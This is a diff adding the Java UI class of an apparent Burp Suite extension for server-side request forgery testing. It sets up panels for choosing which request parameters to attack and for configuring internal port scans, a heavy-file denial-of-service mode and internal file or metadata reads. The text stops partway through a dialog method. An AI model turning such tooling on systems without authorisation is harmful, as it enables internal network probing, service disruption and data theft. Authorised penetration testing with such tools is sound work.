@@ -1,0 +1,2599 @@
+package ninja.ssrf;
+
+import burp.IBurpExtenderCallbacks;
+import burp.IExtensionHelpers;
+import burp.IHttpRequestResponse;
+import burp.ITab;
+import burp.IParameter;
+import burp.IRequestInfo;
+
+import javax.swing.*;
+import javax.swing.table.AbstractTableModel;
+import javax.swing.text.DefaultHighlighter;
+import javax.swing.text.Highlighter;
+import javax.swing.text.BadLocationException;
+import java.awt.*;
+import java.util.ArrayList;
+import java.util.Collections;
+import java.util.HashMap;
+import java.util.List;
+import java.util.Map;
+import java.util.concurrent.ExecutorService;
+import java.util.concurrent.Executors;
+import java.util.concurrent.TimeUnit;
+import java.io.BufferedReader;
+import java.io.File;
+import java.nio.charset.StandardCharsets;
+import java.nio.file.Files;
+
+/**
+ * Internal attack workspace used from NinjaSSRFTab.
+ * Lets the user choose which parameters to attack per target URL.
+ */
+public class NinjaSSRFAttackTab extends JPanel implements ITab {
+
+    private final IBurpExtenderCallbacks callbacks;
+    private final IExtensionHelpers helpers;
+
+    private final JComboBox<String> targetCombo;
+    private final JTextArea requestArea;
+
+    private final JComboBox<ParamGroup> groupCombo;
+    private final DefaultListModel<String> availableModel = new DefaultListModel<>();
+    private final JList<String> availableList = new JList<>(availableModel);
+
+    private final AttackParamsTableModel attackParamsModel = new AttackParamsTableModel();
+    private final JTable attackParamsTable = new JTable(attackParamsModel);
+
+    private final List<SSRFCandidate> targets = new ArrayList<>();
+    private final Map<String, List<AttackParam>> paramsByKey = new HashMap<>();
+    private List<ParamDescriptor> currentParamDescriptors = new ArrayList<>();
+
+    private final Highlighter.HighlightPainter selectionHighlight =
+            new DefaultHighlighter.DefaultHighlightPainter(new Color(255, 255, 150)); // yellow
+
+    private int[] targetIndices; // 1-based numbering per target
+
+    // Internal Port enumeration / XSPA configuration dialog components
+    private JDialog configDialog;
+    private JLabel configTargetLabel;
+    private JRadioButton rbInternalEnum;
+    private JRadioButton rbXspa;
+    private JRadioButton rbInternal127;
+    private JRadioButton rbInternalLocalhost;
+    private JTextField xspaHostField;
+    private JRadioButton rbHttp;
+    private JRadioButton rbHttps;
+    private JRadioButton rbDetStatus;
+    private JRadioButton rbDetBody;
+    private JRadioButton rbDetTime;
+    private JRadioButton rbDetLength;
+    private JTextArea attackLogArea;
+    private JTable resultTable;
+    private PortResultTableModel portResultModel;
+    private JDialog attackDialog;
+    private JLabel attackTargetLabel;
+    private JTable attackTable;
+    private AttackTableModel attackTableModel;
+    private JTextArea attackRequestArea;
+    private JTextArea attackResponseArea;
+    // DoS via heavy file configuration / attack components
+    private JDialog dosConfigDialog;
+    private JLabel dosTargetLabel;
+    private JComboBox<String> dosFileCombo;
+    private JSpinner dosThreadsSpinner;
+    private JSpinner dosMaxRequestsSpinner;
+    private JDialog dosAttackDialog;
+    private JTable dosAttackTable;
+    private DosAttackTableModel dosAttackTableModel;
+    private JTextArea dosAttackRequestArea;
+    private JTextArea dosAttackResponseArea;
+    private volatile boolean dosStopRequested = false;
+    private ExecutorService dosExecutor;
+
+    // Internal file / metadata configuration / attack components
+    private JDialog fileConfigDialog;
+    private JLabel fileTargetLabel;
+    private DefaultListModel<String> fileTargetsModel;
+    private JList<String> fileTargetsList;
+    private JCheckBox fileTryAllCheck;
+    private JTextField fileCustomTargetField;
+    private JSpinner fileThreadsSpinner;
+    private JSpinner fileMaxRequestsSpinner;
+    private JDialog fileAttackDialog;
+    private JTable fileAttackTable;
+    private FileAttackTableModel fileAttackTableModel;
+    private JTextArea fileAttackRequestArea;
+    private JTextArea fileAttackResponseArea;
+    private volatile boolean fileStopRequested = false;
+    private ExecutorService fileExecutor;
+    // Which attack type is currently active in the Attacks tab toolbar
+    private AttackMode activeAttackMode = AttackMode.ALL;
+    private enum AttackMode {
+        ALL, INTERNAL_PORTS, DOS_HEAVY, FILE_METADATA
+    }
+    // Toolbar config buttons (bottom of Attacks tab)
+    private JButton internalConfigButton;
+    private JButton dosConfigButton;
+    private JButton fileConfigButton;
+    private JTextField portStartField;
+    private JTextField portEndField;
+    private JComboBox<String> ninjaBypassesCombo;
+
+    // Threaded scanning control
+    private volatile boolean scanRunning = false;
+    private volatile boolean stopRequested = false;
+    private ExecutorService scanExecutor;
+
+    // Common ports to service names for nicer results display
+    private static final Map<Integer, String> COMMON_PORT_SERVICES = new HashMap<>();
+    static {
+        COMMON_PORT_SERVICES.put(20, "FTP-data");
+        COMMON_PORT_SERVICES.put(21, "FTP");
+        COMMON_PORT_SERVICES.put(22, "SSH");
+        COMMON_PORT_SERVICES.put(23, "Telnet");
+        COMMON_PORT_SERVICES.put(25, "SMTP");
+        COMMON_PORT_SERVICES.put(53, "DNS");
+        COMMON_PORT_SERVICES.put(80, "HTTP");
+        COMMON_PORT_SERVICES.put(110, "POP3");
+        COMMON_PORT_SERVICES.put(143, "IMAP");
+        COMMON_PORT_SERVICES.put(389, "LDAP");
+        COMMON_PORT_SERVICES.put(443, "HTTPS");
+        COMMON_PORT_SERVICES.put(465, "SMTPS");
+        COMMON_PORT_SERVICES.put(587, "SMTP (submission)");
+        COMMON_PORT_SERVICES.put(993, "IMAPS");
+        COMMON_PORT_SERVICES.put(995, "POP3S");
+        COMMON_PORT_SERVICES.put(1433, "MSSQL");
+        COMMON_PORT_SERVICES.put(1521, "Oracle DB");
+        COMMON_PORT_SERVICES.put(2375, "Docker API");
+        COMMON_PORT_SERVICES.put(2376, "Docker API (TLS)");
+        COMMON_PORT_SERVICES.put(3306, "MySQL");
+        COMMON_PORT_SERVICES.put(3389, "RDP");
+        COMMON_PORT_SERVICES.put(5432, "PostgreSQL");
+        COMMON_PORT_SERVICES.put(5601, "Kibana");
+        COMMON_PORT_SERVICES.put(5900, "VNC");
+        COMMON_PORT_SERVICES.put(6379, "Redis");
+        COMMON_PORT_SERVICES.put(7001, "WebLogic");
+        COMMON_PORT_SERVICES.put(7002, "WebLogic HTTPS");
+        COMMON_PORT_SERVICES.put(8000, "HTTP-alt");
+        COMMON_PORT_SERVICES.put(8001, "HTTP-alt");
+        COMMON_PORT_SERVICES.put(8080, "HTTP-alt");
+        COMMON_PORT_SERVICES.put(8081, "HTTP-alt");
+        COMMON_PORT_SERVICES.put(8443, "HTTPS-alt");
+        COMMON_PORT_SERVICES.put(9080, "HTTP-alt");
+    }
+
+    public NinjaSSRFAttackTab(IBurpExtenderCallbacks callbacks) {
+        this.callbacks = callbacks;
+        this.helpers = callbacks.getHelpers();
+
+        setLayout(new BorderLayout());
+
+        // Top: target selector with numbering + Close button
+        JPanel top = new JPanel(new BorderLayout(5, 5));
+        JLabel lbl = new JLabel("Target:");
+        targetCombo = new JComboBox<>();
+        targetCombo.addActionListener(e -> onTargetChanged());
+        top.add(lbl, BorderLayout.WEST);
+        top.add(targetCombo, BorderLayout.CENTER);
+        JButton closeTabBtn = new JButton("Close");
+        closeTabBtn.addActionListener(e -> {
+            java.awt.Component parent = SwingUtilities.getAncestorOfClass(NinjaSSRFTab.class, this);
+            if (parent instanceof NinjaSSRFTab) {
+                ((NinjaSSRFTab) parent).closeAttackTab();
+            }
+        });
+        top.add(closeTabBtn, BorderLayout.EAST);
+        add(top, BorderLayout.NORTH);
+
+        // Request viewer
+        requestArea = new JTextArea(10, 100);
+        requestArea.setEditable(false);
+        requestArea.setFont(new Font("Monospaced", Font.PLAIN, 13));
+        requestArea.setForeground(Color.BLACK);
+        requestArea.setBackground(new Color(250, 250, 245));
+        requestArea.setLineWrap(true);
+        requestArea.setWrapStyleWord(true);
+        JScrollPane reqScroll = new JScrollPane(requestArea);
+        reqScroll.setBorder(BorderFactory.createTitledBorder("Request"));
+
+        // Parameter panels
+        JPanel paramsPanel = new JPanel(new GridLayout(1, 2, 8, 0));
+
+        // Left: Available parameters, grouped
+        JPanel leftParams = new JPanel(new BorderLayout(4, 4));
+        groupCombo = new JComboBox<>(ParamGroup.values());
+        groupCombo.addActionListener(e -> refreshAvailableList());
+        leftParams.add(groupCombo, BorderLayout.NORTH);
+
+        availableList.setSelectionMode(ListSelectionModel.SINGLE_SELECTION);
+        availableList.addListSelectionListener(e -> {
+            if (!e.getValueIsAdjusting()) onAvailableSelected();
+        });
+        availableList.setCellRenderer(new AvailableParamRenderer());
+        availableList.addMouseListener(new java.awt.event.MouseAdapter() {
+            @Override
+            public void mouseClicked(java.awt.event.MouseEvent e) {
+                int index = availableList.locationToIndex(e.getPoint());
+                if (index < 0) return;
+                availableList.setSelectedIndex(index);
+
+                // Treat clicks near the right edge of the cell as a click on the [+] "button".
+                java.awt.Rectangle cellBounds = availableList.getCellBounds(index, index);
+                if (cellBounds != null) {
+                    int hotspotWidth = 40; // rightmost pixels reserved for [+]
+                    int hotspotStartX = cellBounds.x + cellBounds.width - hotspotWidth;
+                    if (e.getX() >= hotspotStartX) {
+                        addSelectedParams();
+                    }
+                }
+            }
+        });
+        leftParams.add(new JScrollPane(availableList), BorderLayout.CENTER);
+        leftParams.setBorder(BorderFactory.createTitledBorder("Available parameters"));
+
+        // Right: parameters to attack, with small Remove button on the right
+        JPanel rightParams = new JPanel(new BorderLayout(4, 4));
+        attackParamsTable.setFillsViewportHeight(true);
+        rightParams.setBorder(BorderFactory.createTitledBorder("Parameters to attack"));
+        rightParams.add(new JScrollPane(attackParamsTable), BorderLayout.CENTER);
+
+        JButton removeParamBtn = new JButton("X");
+        removeParamBtn.setFont(removeParamBtn.getFont().deriveFont(11f));
+        removeParamBtn.setMargin(new Insets(0, 10, 0, 10));
+        removeParamBtn.setPreferredSize(new Dimension(36, 18));
+        removeParamBtn.addActionListener(e -> removeSelectedAttackParam());
+        JPanel rightButtonsEast = new JPanel(new GridLayout(2, 1, 0, 4));
+        rightButtonsEast.add(removeParamBtn);
+        rightParams.add(rightButtonsEast, BorderLayout.EAST);
+
+        paramsPanel.add(leftParams);
+        paramsPanel.add(rightParams);
+
+        JSplitPane split = new JSplitPane(JSplitPane.VERTICAL_SPLIT, reqScroll, paramsPanel);
+        split.setResizeWeight(0.5);
+        add(split, BorderLayout.CENTER);
+
+        internalConfigButton = new JButton("Internal Port enumeration / XSPA configuration");
+        internalConfigButton.addActionListener(e -> {
+            java.awt.Component parent = SwingUtilities.getAncestorOfClass(NinjaSSRFTab.class, this);
+            if (parent instanceof NinjaSSRFTab) {
+                ((NinjaSSRFTab) parent).openInternalConfigForCurrentTarget();
+            }
+        });
+        dosConfigButton = new JButton("Heavy file DoS configuration");
+        dosConfigButton.addActionListener(e -> {
+            java.awt.Component parent = SwingUtilities.getAncestorOfClass(NinjaSSRFTab.class, this);
+            if (parent instanceof NinjaSSRFTab) {
+                ((NinjaSSRFTab) parent).openDosConfigForCurrentTarget();
+            }
+        });
+        fileConfigButton = new JButton("Internal file / metadata configuration");
+        fileConfigButton.addActionListener(e -> {
+            java.awt.Component parent = SwingUtilities.getAncestorOfClass(NinjaSSRFTab.class, this);
+            if (parent instanceof NinjaSSRFTab) {
+                ((NinjaSSRFTab) parent).openFileConfigForCurrentTarget();
+            }
+        });
+        JPanel bottom = new JPanel(new FlowLayout(FlowLayout.CENTER, 10, 0));
+        bottom.add(internalConfigButton);
+        bottom.add(dosConfigButton);
+        bottom.add(fileConfigButton);
+        updateAttackToolbarVisibility();
+        add(bottom, BorderLayout.SOUTH);
+    }
+
+    public void setActiveAttackModeInternalPorts() {
+        this.activeAttackMode = AttackMode.INTERNAL_PORTS;
+        updateAttackToolbarVisibility();
+    }
+
+    public void setActiveAttackModeDosHeavy() {
+        this.activeAttackMode = AttackMode.DOS_HEAVY;
+        updateAttackToolbarVisibility();
+    }
+
+    public void setActiveAttackModeFileMetadata() {
+        this.activeAttackMode = AttackMode.FILE_METADATA;
+        updateAttackToolbarVisibility();
+    }
+
+    public void setActiveAttackModeAll() {
+        this.activeAttackMode = AttackMode.ALL;
+        updateAttackToolbarVisibility();
+    }
+
+    private void updateAttackToolbarVisibility() {
+        if (internalConfigButton == null || dosConfigButton == null || fileConfigButton == null) {
+            return;
+        }
+        switch (activeAttackMode) {
+            case INTERNAL_PORTS:
+                internalConfigButton.setVisible(true);
+                dosConfigButton.setVisible(false);
+                fileConfigButton.setVisible(false);
+                break;
+            case DOS_HEAVY:
+                internalConfigButton.setVisible(false);
+                dosConfigButton.setVisible(true);
+                fileConfigButton.setVisible(false);
+                break;
+            case FILE_METADATA:
+                internalConfigButton.setVisible(false);
+                dosConfigButton.setVisible(false);
+                fileConfigButton.setVisible(true);
+                break;
+            case ALL:
+            default:
+                internalConfigButton.setVisible(true);
+                dosConfigButton.setVisible(true);
+                fileConfigButton.setVisible(true);
+                break;
+        }
+    }
+
+    /**
+     * Called by the analysis tab when the user selects "Attack All".
+     * De-duplicates by method+URL and numbers targets starting from 1.
+     */
+    public void openAttackFor(List<SSRFCandidate> selected) {
+        if (selected == null || selected.isEmpty()) {
+            return;
+        }
+        Map<String, SSRFCandidate> byKey = new HashMap<>();
+        for (SSRFCandidate c : selected) {
+            byKey.putIfAbsent(keyFor(c), c);
+        }
+        targets.clear();
+        targets.addAll(byKey.values());
+
+        targetIndices = new int[targets.size()];
+        targetCombo.removeAllItems();
+        for (int i = 0; i < targets.size(); i++) {
+            SSRFCandidate c = targets.get(i);
+            int num = i + 1;
+            targetIndices[i] = num;
+            String label = "#" + num + " [" + c.getMethod() + "] " + c.getUrl();
+            targetCombo.addItem(label);
+        }
+        if (!targets.isEmpty()) {
+            targetCombo.setSelectedIndex(0);
+            loadTarget(0, true);
+        }
+    }
+
+    /**
+     * Prepare the DoS via heavy file configuration for the currently selected target.
+     * Called when the user opens the DoS/Heavy-file configuration tab.
+     */
+    public void showDosConfigForCurrentTarget() {
+        int idx = targetCombo.getSelectedIndex();
+        if (idx < 0 || idx >= targets.size()) {
+            return;
+        }
+        SSRFCandidate c = targets.get(idx);
+        ensureDosConfigDialog();
+        String label = "#" + targetIndices[idx] + " [" + c.getMethod() + "] " + c.getUrl();
+        dosTargetLabel.setText(label);
+    }
+
+    /**
+     * Prepare the Internal file / metadata configuration for the currently selected target.
+     * Called when the user opens the Internal files / Metadata configuration tab.
+     */
+    public void showFileConfigForCurrentTarget() {
+        int idx = targetCombo.getSelectedIndex();
+        if (idx < 0 || idx >= targets.size()) {
+            return;
+        }
+        SSRFCandidate c = targets.get(idx);
+        ensureFileConfigDialog();
+        String label = "#" + targetIndices[idx] + " [" + c.getMethod() + "] " + c.getUrl();
+        fileTargetLabel.setText(label);
+    }
+
+    private void onTargetChanged() {
+        int idx = targetCombo.getSelectedIndex();
+        if (idx >= 0 && idx < targets.size()) {
+            loadTarget(idx, false);
+        }
+    }
+
+    private void loadTarget(int idx, boolean firstTimeForSelection) {
+        SSRFCandidate c = targets.get(idx);
+        IHttpRequestResponse msg = c.getMessageInfo();
+        if (msg == null) {
+            requestArea.setText("");
+            availableModel.clear();
+            currentParamDescriptors = new ArrayList<>();
+            attackParamsModel.setParams(new ArrayList<>());
+            return;
+        }
+        byte[] req = msg.getRequest();
+        if (req == null) {
+            requestArea.setText("");
+            availableModel.clear();
+            currentParamDescriptors = new ArrayList<>();
+            attackParamsModel.setParams(new ArrayList<>());
+            return;
+        }
+        String reqText = helpers.bytesToString(req);
+        requestArea.setText(reqText);
+        clearHighlights();
+
+        IRequestInfo info = helpers.analyzeRequest(msg.getHttpService(), req);
+        java.util.List<IParameter> params = info.getParameters();
+        java.util.List<ParamDescriptor> descriptors = new ArrayList<>();
+
+        int bodyOffset = info.getBodyOffset();
+
+        // URL, body, cookie params
+        if (params != null) {
+            for (IParameter p : params) {
+                String name = p.getName();
+                byte type = p.getType();
+                ParamGroup group;
+                if (type == IParameter.PARAM_URL) group = ParamGroup.URL_PARAMS;
+                else if (type == IParameter.PARAM_BODY) group = ParamGroup.BODY_PARAMS;
+                else if (type == IParameter.PARAM_COOKIE) group = ParamGroup.COOKIES;
+                else group = ParamGroup.OTHER;
+                descriptors.add(new ParamDescriptor(name, type, group, p.getValueStart(), p.getValueEnd()));
+            }
+        }
+
+        // Headers group
+        java.util.List<String> headers = info.getHeaders();
+        if (headers != null && headers.size() > 1) { // skip request line
+            StringBuilder sb = new StringBuilder(reqText);
+            int headerStartOffset = reqText.indexOf("\r\n") + 2; // after request line
+            for (int i = 1; i < headers.size(); i++) {
+                String h = headers.get(i);
+                int idxInText = reqText.indexOf(h, headerStartOffset);
+                if (idxInText >= 0) {
+                    int end = idxInText + h.length();
+                    descriptors.add(new ParamDescriptor(h, (byte)0, ParamGroup.HEADERS, idxInText, end));
+                    headerStartOffset = end;
+                }
+            }
+        }
+
+        currentParamDescriptors = descriptors;
+        refreshAvailableList();
+
+        String key = keyFor(c);
+        List<AttackParam> current = paramsByKey.get(key);
+        if (current == null) {
+            current = new ArrayList<>();
+            // Pre-seed with the auto-detected parameter (if any).
+            String autoName = c.getParamName();
+            if (autoName != null && !autoName.isEmpty() && params != null) {
+                for (IParameter p : params) {
+                    if (autoName.equals(p.getName())) {
+                        String loc = typeLabel(p.getType());
+                        current.add(new AttackParam(targetIndices[idx], autoName, loc, "auto"));
+                        break;
+                    }
+                }
+            }
+            paramsByKey.put(key, current);
+        }
+        attackParamsModel.setParams(current);
+    }
+
+    private void refreshAvailableList() {
+        availableModel.clear();
+        if (currentParamDescriptors == null) return;
+        ParamGroup selectedGroup = (ParamGroup) groupCombo.getSelectedItem();
+        if (selectedGroup == null) selectedGroup = ParamGroup.URL_PARAMS;
+        for (ParamDescriptor d : currentParamDescriptors) {
+            if (groupOf(d) != selectedGroup) continue;
+            String label = d.name;
+            if (selectedGroup == ParamGroup.HEADERS) {
+                label = d.name; // full header line
+            }
+            availableModel.addElement(label);
+        }
+    }
+
+    private void onAvailableSelected() {
+        clearHighlights();
+        int idx = availableList.getSelectedIndex();
+        if (idx < 0 || idx >= availableModel.size()) return;
+        ParamGroup selectedGroup = (ParamGroup) groupCombo.getSelectedItem();
+        if (selectedGroup == null) selectedGroup = ParamGroup.URL_PARAMS;
+
+        int seen = -1;
+        for (ParamDescriptor d : currentParamDescriptors) {
+            if (groupOf(d) != selectedGroup) continue;
+            seen++;
+            if (seen == idx) {
+                if (d.start >= 0 && d.end > d.start) {
+                    Highlighter h = requestArea.getHighlighter();
+                    try {
+                        h.addHighlight(d.start, d.end, selectionHighlight);
+                        requestArea.setCaretPosition(d.start);
+                    } catch (BadLocationException ignored) {}
+                }
+                break;
+            }
+        }
+    }
+
+    private void clearHighlights() {
+        requestArea.getHighlighter().removeAllHighlights();
+    }
+
+    private void addSelectedParams() {
+        int targetIdx = targetCombo.getSelectedIndex();
+        if (targetIdx < 0 || targetIdx >= targets.size()) return;
+        SSRFCandidate target = targets.get(targetIdx);
+        String key = keyFor(target);
+        List<AttackParam> list = paramsByKey.computeIfAbsent(key, k -> new ArrayList<>());
+
+        int idx = availableList.getSelectedIndex();
+        if (idx < 0) return;
+
+        ParamGroup selectedGroup = (ParamGroup) groupCombo.getSelectedItem();
+        if (selectedGroup == null) selectedGroup = ParamGroup.URL_PARAMS;
+
+        int seen = -1;
+        for (ParamDescriptor d : currentParamDescriptors) {
+            if (groupOf(d) != selectedGroup) continue;
+            seen++;
+            if (seen == idx) {
+                String loc = groupLabel(selectedGroup, d.type);
+                boolean exists = list.stream().anyMatch(ap -> ap.targetIndex == targetIndices[targetIdx]
+                        && ap.name.equals(d.name) && ap.location.equals(loc));
+                if (!exists) {
+                    list.add(new AttackParam(targetIndices[targetIdx], d.name, loc, "manual"));
+                }
+                break;
+            }
+        }
+        attackParamsModel.setParams(list);
+    }
+
+    private void removeSelectedAttackParam() {
+        int row = attackParamsTable.getSelectedRow();
+        if (row < 0) return;
+        int targetIdx = targetCombo.getSelectedIndex();
+        if (targetIdx < 0 || targetIdx >= targets.size()) return;
+        SSRFCandidate target = targets.get(targetIdx);
+        String key = keyFor(target);
+        List<AttackParam> list = paramsByKey.get(key);
+        if (list == null || row >= list.size()) return;
+        list.remove(row);
+        attackParamsModel.setParams(list);
+    }
+
+    private static String typeLabel(byte type) {
+        if (type == IParameter.PARAM_URL) return "URL";
+        if (type == IParameter.PARAM_BODY) return "Body";
+        if (type == IParameter.PARAM_COOKIE) return "Cookie";
+        return "Other";
+    }
+
+    private static String keyFor(SSRFCandidate c) {
+        return c.getMethod() + "|" + c.getUrl();
+    }
+
+    private static ParamGroup groupOf(ParamDescriptor d) {
+        return d.group;
+    }
+
+    private static String groupLabel(ParamGroup g, byte type) {
+        switch (g) {
+            case URL_PARAMS: return "URL";
+            case BODY_PARAMS: return "Body";
+            case COOKIES: return "Cookie";
+            case HEADERS: return "Header";
+            default: return typeLabel(type);
+        }
+    }
+
+    @Override
+    public String getTabCaption() {
+        return "Ninja SSRF Attacks";
+    }
+
+    @Override
+    public Component getUiComponent() {
+        return this;
+    }
+
+    private enum ParamGroup {
+        URL_PARAMS("URL params"),
+        HEADERS("Headers"),
+        COOKIES("Cookie values"),
+        BODY_PARAMS("Body params"),
+        OTHER("Other");
+
+        private final String label;
+        ParamGroup(String label) { this.label = label; }
+        @Override public String toString() { return label; }
+    }
+
+    private static class ParamDescriptor {
+        final String name;
+        final byte type;
+        final ParamGroup group;
+        final int start;
+        final int end;
+        ParamDescriptor(String name, byte type, ParamGroup group, int start, int end) {
+            this.name = name;
+            this.type = type;
+            this.group = group;
+            this.start = start;
+            this.end = end;
+        }
+    }
+
+    private static class AttackParam {
+        final int targetIndex; // #1, #2, ...
+        final String name;
+        final String location;
+        final String source; // auto or manual
+        AttackParam(int targetIndex, String name, String location, String source) {
+            this.targetIndex = targetIndex;
+            this.name = name;
+            this.location = location;
+            this.source = source;
+        }
+    }
+
+    private static class AttackParamsTableModel extends AbstractTableModel {
+        private final String[] cols = {"#", "Target #", "Param", "Location", "Source"};
+        private List<AttackParam> rows = new ArrayList<>();
+
+        public void setParams(List<AttackParam> params) {
+            this.rows = new ArrayList<>(params);
+            fireTableDataChanged();
+        }
+
+        @Override
+        public int getRowCount() {
+            return rows.size();
+        }
+
+        @Override
+        public int getColumnCount() {
+            return cols.length;
+        }
+
+        @Override
+        public String getColumnName(int column) {
+            return cols[column];
+        }
+
+        @Override
+        public Object getValueAt(int rowIndex, int columnIndex) {
+            AttackParam p = rows.get(rowIndex);
+            switch (columnIndex) {
+                case 0: return rowIndex + 1;
+                case 1: return p.targetIndex;
+                case 2: return p.name;
+                case 3: return p.location;
+                case 4: return p.source;
+                default: return "";
+            }
+        }
+    }
+
+    /**
+     * Row model for Internal Port enumeration / XSPA results – only open ports are added here.
+     */
+    private static class PortResult {
+        final int port;
+        final String service;
+        final String note;
+        PortResult(int port, String service, String note) {
+            this.port = port;
+            this.service = service;
+            this.note = note;
+        }
+    }
+
+    private static class PortResultTableModel extends AbstractTableModel {
+        private final String[] cols = {"Port", "Service", "Notes"};
+        private final java.util.List<PortResult> rows = new java.util.ArrayList<>();
+
+        void addResult(int port, String service, String note) {
+            rows.add(new PortResult(port, service, note));
+            fireTableRowsInserted(rows.size() - 1, rows.size() - 1);
+        }
+
+        void clear() {
+            int size = rows.size();
+            if (size == 0) return;
+            rows.clear();
+            fireTableRowsDeleted(0, size - 1);
+        }
+
+        @Override
+        public int getRowCount() {
+            return rows.size();
+        }
+
+        @Override
+        public int getColumnCount() {
+            return cols.length;
+        }
+
+        @Override
+        public String getColumnName(int column) {
+            return cols[column];
+        }
+
+        @Override
+        public Object getValueAt(int rowIndex, int columnIndex) {
+            PortResult r = rows.get(rowIndex);
+            switch (columnIndex) {
+                case 0: return r.port;
+                case 1: return r.service;
+                case 2: return r.note;
+                default: return "";
+            }
+        }
+    }
+
+    private static class AttackRow {
+        final int port;
+        final String url;
+        final int status;
+        final long elapsedMs;
+        final int length;
+        final byte[] request;
+        final byte[] response;
+
+        AttackRow(int port, String url, int status, long elapsedMs, int length,
+                  byte[] request, byte[] response) {
+            this.port = port;
+            this.url = url;
+            this.status = status;
+            this.elapsedMs = elapsedMs;
+            this.length = length;
+            this.request = request;
+            this.response = response;
+        }
+    }
+
+    private static class AttackTableModel extends AbstractTableModel {
+        private final String[] cols = {"#", "Port", "Status", "Time (ms)", "Length", "URL"};
+        private final java.util.List<AttackRow> rows = new java.util.ArrayList<>();
+
+        void addAttack(int port, String url, int status, long elapsedMs, int length,
+                       byte[] request, byte[] response) {
+            rows.add(new AttackRow(port, url, status, elapsedMs, length, request, response));
+            int idx = rows.size() - 1;
+            fireTableRowsInserted(idx, idx);
+        }
+
+        void clear() {
+            int size = rows.size();
+            if (size == 0) return;
+            rows.clear();
+            fireTableRowsDeleted(0, size - 1);
+        }
+
+        @Override
+        public int getRowCount() {
+            return rows.size();
+        }
+
+        @Override
+        public int getColumnCount() {
+            return cols.length;
+        }
+
+        @Override
+        public String getColumnName(int column) {
+            return cols[column];
+        }
+
+        @Override
+        public Object getValueAt(int rowIndex, int columnIndex) {
+            AttackRow r = rows.get(rowIndex);
+            switch (columnIndex) {
+                case 0: return rowIndex + 1;
+                case 1: return r.port;
+                case 2: return r.status;
+                case 3: return r.elapsedMs;
+                case 4: return r.length;
+                case 5: return r.url;
+                default: return "";
+            }
+        }
+
+        AttackRow getRow(int index) {
+            if (index < 0 || index >= rows.size()) return null;
+            return rows.get(index);
+        }
+    }
+
+    private static class DosAttackRow {
+        final int index;
+        final int status;
+        final long elapsedMs;
+        final int length;
+        final String url;
+        final byte[] request;
+        final byte[] response;
+
+        DosAttackRow(int index, int status, long elapsedMs, int length, String url,
+                     byte[] request, byte[] response) {
+            this.index = index;
+            this.status = status;
+            this.elapsedMs = elapsedMs;
+            this.length = length;
+            this.url = url;
+            this.request = request;
+            this.response = response;
+        }
+    }
+
+    private static class DosAttackTableModel extends AbstractTableModel {
+        private final String[] cols = {"#", "Status", "Time (ms)", "Length", "URL"};
+        private final java.util.List<DosAttackRow> rows = new java.util.ArrayList<>();
+
+        void addAttack(DosAttackRow row) {
+            rows.add(row);
+            int idx = rows.size() - 1;
+            fireTableRowsInserted(idx, idx);
+        }
+
+        void clear() {
+            int size = rows.size();
+            if (size == 0) return;
+            rows.clear();
+            fireTableRowsDeleted(0, size - 1);
+        }
+
+        @Override
+        public int getRowCount() {
+            return rows.size();
+        }
+
+        @Override
+        public int getColumnCount() {
+            return cols.length;
+        }
+
+        @Override
+        public String getColumnName(int column) {
+            return cols[column];
+        }
+
+        @Override
+        public Object getValueAt(int rowIndex, int columnIndex) {
+            DosAttackRow r = rows.get(rowIndex);
+            switch (columnIndex) {
+                case 0: return r.index;
+                case 1: return r.status;
+                case 2: return r.elapsedMs;
+                case 3: return r.length;
+                case 4: return r.url;
+                default: return "";
+            }
+        }
+
+        DosAttackRow getRow(int index) {
+            if (index < 0 || index >= rows.size()) return null;
+            return rows.get(index);
+        }
+    }
+
+    private static class FileAttackRow {
+        final int index;
+        final String target;
+        final int status;
+        final long elapsedMs;
+        final int length;
+        final byte[] request;
+        final byte[] response;
+
+        FileAttackRow(int index, String target, int status, long elapsedMs, int length,
+                      byte[] request, byte[] response) {
+            this.index = index;
+            this.target = target;
+            this.status = status;
+            this.elapsedMs = elapsedMs;
+            this.length = length;
+            this.request = request;
+            this.response = response;
+        }
+    }
+
+    private static class FileAttackTableModel extends AbstractTableModel {
+        private final String[] cols = {"#", "Target", "Status", "Time (ms)", "Length"};
+        private final java.util.List<FileAttackRow> rows = new java.util.ArrayList<>();
+
+        void addAttack(FileAttackRow row) {
+            rows.add(row);
+            int idx = rows.size() - 1;
+            fireTableRowsInserted(idx, idx);
+        }
+
+        void clear() {
+            int size = rows.size();
+            if (size == 0) return;
+            rows.clear();
+            fireTableRowsDeleted(0, size - 1);
+        }
+
+        @Override
+        public int getRowCount() {
+            return rows.size();
+        }
+
+        @Override
+        public int getColumnCount() {
+            return cols.length;
+        }
+
+        @Override
+        public String getColumnName(int column) {
+            return cols[column];
+        }
+
+        @Override
+        public Object getValueAt(int rowIndex, int columnIndex) {
+            FileAttackRow r = rows.get(rowIndex);
+            switch (columnIndex) {
+                case 0: return r.index;
+                case 1: return r.target;
+                case 2: return r.status;
+                case 3: return r.elapsedMs;
+                case 4: return r.length;
+                default: return "";
+            }
+        }
+
+        FileAttackRow getRow(int index) {
+            if (index < 0 || index >= rows.size()) return null;
+            return rows.get(index);
+        }
+    }
+
+    /**
+     * Show the Internal Port enumeration / XSPA configuration dialog
+     * for the currently selected target.
+     */
+    public void showInternalConfigForCurrentTarget() {
+        int idx = targetCombo.getSelectedIndex();
+        if (idx < 0 || idx >= targets.size()) {
+            JOptionPane.showMessageDialog(this,
+                    "Select a target first in the Attacks tab.",
+                    "Ninja SSRF", JOptionPane.INFORMATION_MESSAGE);
+            return;
+        }
+        SSRFCandidate c = targets.get(idx);
+        ensureConfigDialog();
+        String label = "#" + targetIndices[idx] + " [" + c.getMethod() + "] " + c.getUrl();
+        configTargetLabel.setText(label);
+
+        // Default options
+        rbInternalEnum.setSelected(true);
+        rbInternal127.setSelected(true);
+        rbHttp.setSelected(true);
+        rbDetStatus.setSelected(true);
+        xspaHostField.setText("");
+        attackLogArea.setText("");
+
+        // Sync Ninja Bypasses from shared config (so all config windows show same value)
+        if (ninjaBypassesCombo != null) {
+            ninjaBypassesCombo.setSelectedItem(NinjaBypassConfig.getCurrentBypass());
+        }
+
+        // When embedded as a tab, the parent tab container will handle selection;
+        // here we only refresh the values shown in the configuration UI.
+    }
+
+    /**
+     * Open (or reuse) an Intruder-style attack window to show per-request details.
+     */
+    private void openAttackDialog(String scheme, String host, int startPort, int endPort) {
+        if (attackDialog == null) {
+            java.awt.Window owner = SwingUtilities.getWindowAncestor(this);
+            attackDialog = new JDialog(owner, "Ninja SSRF Attack", Dialog.ModalityType.MODELESS);
+            attackDialog.setLayout(new BorderLayout(5, 5));
+
+            // Header with target label and controls
+            JPanel header = new JPanel(new BorderLayout(5, 5));
